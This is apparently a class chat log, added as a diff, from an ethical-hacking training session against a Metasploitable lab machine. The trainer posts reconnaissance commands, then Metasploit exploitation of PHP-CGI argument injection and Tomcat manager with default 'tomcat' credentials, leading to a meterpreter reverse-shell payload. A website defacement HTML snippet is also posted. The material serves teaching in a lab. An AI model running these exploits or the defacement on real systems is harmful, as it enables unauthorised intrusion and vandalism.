@@ -1,0 +1,71 @@
+00:25:07	Pranati Sethy:	1
+00:25:15	subhani shaik:	1
+00:25:28	Mohammed Misbahuddin:	sir 2 min please
+00:47:28	subhani shaik:	Hi sir
+00:47:35	HS Trainer:	Replying to "Hi sir"
+
+hi
+00:47:36	subhani shaik:	it seems mic got muted
+00:47:49	Mohammed Misbahuddin:	sir please unmute
+00:53:04	sai karthik sastry guggilla:	81 port
+00:53:16	HS Trainer:	Practical 1:Footprinting webserver hosted on webports using nmapsudo nmap -p80,81,443,8080,8180 -sS -sV targetip/domain
+00:57:05	sai karthik sastry guggilla:	1
+00:57:07	subhani shaik:	1
+00:57:12	Srividya P:	1
+00:58:15	Prateeksha Hugar:	yes sir
+00:59:53	HS Trainer:	Practical 2:Foot printing webserver software using whatwebwhatweb -v http://metasploitableosipwhatweb -v https://www.hackerschool.in
+01:12:19	HS Trainer:	Practical 3:Footprinting directories of a webserver using dirbdirb http://metasploitableosip > port80.txtdirb http://metasploitableosip:8180 > port8180.txt
+01:23:14	HS Trainer:	webserver vulnerability scanning using niktonikto -host http://metasploitableosip -o port80.html
+01:26:49	sai karthik sastry guggilla:	1
+01:30:28	HS Trainer:	sudo service nessusd start
+01:30:52	HS Trainer:	sudo ifconfig lo
+01:37:17	sai karthik sastry guggilla:	SIR IN PORT SCAN WE CAN MAKE 80 AND 8180
+01:38:47	HS Trainer:	use this commands in terminal "cd /opt/nessus/sbin/" and " sudo ./nessuscli lsuser" and "sudo ./nessuscli chpasswd <username>"
+01:38:58	HS Trainer:	use this commands in terminal cd /opt/nessus/sbin/ and sudo ./nessuscli lsuser and sudo ./nessuscli chpasswd <username>"
+01:47:05	sai karthik sastry guggilla:	advance scan is also working
+01:59:44	sai karthik sastry guggilla:	sir meanwhile we will take break
+02:00:06	sai karthik sastry guggilla:	yes sir
+02:00:31	HS Trainer:	break for 10 minutes
+02:11:56	sai karthik sastry guggilla:	going on
+02:21:25	HS Trainer:	sudo msfconsole
+02:22:21	HS Trainer:	search php cgi
+02:24:24	HS Trainer:	use  exploit/multi/http/php_cgi_arg_injection
+02:25:05	HS Trainer:	show options
+02:27:59	HS Trainer:	set RHOSTS metasploitableosip
+02:28:48	HS Trainer:	exploit
+02:29:23	Prateeksha Hugar:	1
+02:29:23	sai karthik sastry guggilla:	1
+02:29:24	Srividya P:	1
+02:35:56	HS Trainer:	<html><body><h1>You are hacked by Hakoora</h1><marquee><h2>Greets to Evening Batch Hackers</h2></marquee></body></html>
+02:38:52	sai karthik sastry guggilla:	no
+02:38:53	Prateeksha Hugar:	yes sir
+02:38:55	sai karthik sastry guggilla:	yes
+02:38:57	Srividya P:	yes
+02:43:33	sai karthik sastry guggilla:	yes
+02:47:36	HS Trainer:	Attack Practical 2:Exploiting Apache tomcat 5.5 version webserver using weak or default credentials for tomcat manager used
+02:48:51	Prateeksha Hugar:	yes
+02:52:55	HS Trainer:	search tomcat
+02:54:21	HS Trainer:	use auxiliary/scanner/http/tomcat_mgr_login
+02:57:17	HS Trainer:	set RHOSTS metasploitableosip
+02:57:24	HS Trainer:	set RPORT 8180
+03:00:38	HS Trainer:	search tomcat_mgr
+03:01:24	HS Trainer:	use exploit/multi/http/tomcat_mgr_deploy
+03:01:58	HS Trainer:	show options
+03:03:32	HS Trainer:	set RHOSTS metasploitableosipset RPORT 8180
+03:04:20	HS Trainer:	set HttpUsername tomcat
+03:04:28	HS Trainer:	set HttpPassword tomcat
+03:05:13	HS Trainer:	exploit
+03:05:37	sai karthik sastry guggilla:	1
+03:06:40	sai karthik sastry guggilla:	run
+03:07:54	Prateeksha Hugar:	no sir
+03:09:17	HS Trainer:	set TARGET 3
+03:10:00	HS Trainer:	set payload linux/x86/meterpreter/reverse_tcp
+03:10:37	HS Trainer:	show options
+03:10:42	HS Trainer:	exploit
+03:10:45	Prateeksha Hugar:	got it
+03:10:53	Srividya P:	yes
+03:23:42	HS Trainer:	Pentester Lab: S2-052 ~ VulnHub
+03:24:08	sai karthik sastry guggilla:	sir in kali or windows
+03:25:02	Deekshith A:	Replying to "sir in kali or windo..."
+
+windows
